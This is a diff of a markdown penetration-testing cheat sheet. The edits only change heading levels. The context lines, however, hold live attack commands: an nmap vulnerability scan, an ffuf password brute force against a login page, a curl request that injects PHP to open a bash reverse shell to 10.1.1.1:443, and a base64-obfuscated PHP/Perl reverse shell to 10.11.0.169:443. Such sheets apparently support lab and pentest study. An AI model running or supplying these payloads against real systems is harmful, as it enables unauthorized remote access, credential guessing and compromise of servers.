@@ -6,7 +6,7 @@
 
 
 
-#### * Nmap Scanning
+### * Nmap Scanning
 
 ***
 
@@ -22,7 +22,7 @@
 
 `nmap --script vuln target -p445`
 
-#### * Directory Traversal
+### * Directory Traversal
 
 ***
 
@@ -50,7 +50,7 @@
 
 `ffuf -w /usr/share/wordlists/rockyou.txt -X POST -d "username=admin\&password=FUZZ" https://target/login.php -fc 401`
 
-#### * Web Tools
+### * Web Tools
 
 ***
 
@@ -78,7 +78,7 @@
 
 `curl -s --data "<? echo shell_exec('bash -i >& /dev/tcp/10.1.1.1/443 0>&1');?>" "http://target/admin.php?path=php://input%00"`
 
-#### * File Transfers
+### * File Transfers
 
 ***
 ##### Running a Python Web HTTP Server
@@ -151,7 +151,7 @@
 
 nano/vi the file and copy paste in.
 
-#### * Interactive Shell
+### * Interactive Shell
 ***
 
 **_Enter while in reverse shell_**
@@ -207,7 +207,7 @@ nano/vi the file and copy paste in.
 
 `<?php $i=base64_decode("cGVybCAtZSAndXNlIFNvY2tldDskaT0iMTAuMTEuMC4xNjkiOyRwPTQ0Mztzb2NrZXQoUyxQRl9JTkVULFNPQ0tfU1RSRUFNLGdldHByb3RvYnluYW1lKCJ0Y3AiKSk7aWYoY29ubmVjdChTLHNvY2thZGRyX2luKCRwLGluZXRfYXRvbigkaSkpKSl7b3BlbihTVERJTiwiPiZTIik7b3BlbihTVERPVVQsIj4mUyIpO29wZW4oU1RERVJSLCI+JlMiKTtleGVjKCIvYmluL3NoIC1pIik7fTsn==");echo system($i);?>`
 
-#### * MSFVenom
+### * MSFVenom
 ***
 
 
